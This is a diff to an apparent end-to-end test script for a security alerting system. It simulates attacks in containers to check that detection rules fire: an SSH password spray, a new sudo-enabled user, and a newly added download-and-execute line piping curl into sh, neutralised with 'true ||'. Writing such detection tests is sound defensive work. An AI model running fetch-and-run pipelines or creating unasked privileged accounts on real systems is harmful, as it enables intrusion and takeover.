@@ -66,16 +66,16 @@ for image in $IMAGES; do
 
   # rsyslog's own "exiting on signal" line is emitted during shutdown and is not
   # forwarded reliably (no systemd in these containers), so send the same text
-  # through the real forwarding path: event -> normalized -> R00 alert (WP-09).
+  # through the real forwarding path: event -> normalized -> R10 alert (WP-12).
   $DOCKER exec "$cid" logger -p syslog.info -t rsyslogd '[origin software="rsyslogd"] exiting on signal 15.'
   alerted=0
   for _ in $(seq 1 60); do
-    if cli alerts list --tenant "$TENANT" --limit 50 | awk -F'\t' '$3=="R00"' | grep -q .; then
+    if cli alerts list --tenant "$TENANT" --limit 50 | awk -F'\t' '$3=="R10"' | grep -q "rsyslog stopped"; then
       alerted=1; break
     fi
     sleep 1
   done
-  if [ $alerted -eq 1 ]; then echo "detected: R00 alert for stopped rsyslog"; else echo "FAIL: no R00 alert"; fail=1; fi
+  if [ $alerted -eq 1 ]; then echo "detected: R10 alert for stopped rsyslog"; else echo "FAIL: no R10 alert"; fail=1; fi
 
   # A password spray that ends in a login, in sshd's format (WP-10): R01 + R02.
   $DOCKER exec "$cid" sh -c '
@@ -85,10 +85,12 @@ for image in $IMAGES; do
     logger -p auth.info -t sshd "Accepted password for deploy from 203.0.113.66 port 4243 ssh2"'
   # Real account tools (WP-11): new user (R05), added to sudo (R06).
   $DOCKER exec "$cid" sh -c 'useradd -m e2e-mallory && gpasswd -a e2e-mallory sudo >/dev/null'
-  for rule in R01 R02 R05 R06; do
+  # A download-and-execute through real sudo (WP-12, R12). "true ||" means nothing is fetched.
+  $DOCKER exec "$cid" sudo sh -c 'true || curl -s http://127.0.0.1:9/e2e-dl | sh'
+  for rule in R01 R02 R05 R06 R12; do
     found=0
     for _ in $(seq 1 60); do
-      if cli alerts list --tenant "$TENANT" --limit 50 | awk -F'\t' -v r="$rule" '$3==r' | grep -qE '203.0.113.66|e2e-mallory'; then
+      if cli alerts list --tenant "$TENANT" --limit 50 | awk -F'\t' -v r="$rule" '$3==r' | grep -qE '203.0.113.66|e2e-mallory|e2e-dl'; then
         found=1; break
       fi
       sleep 1
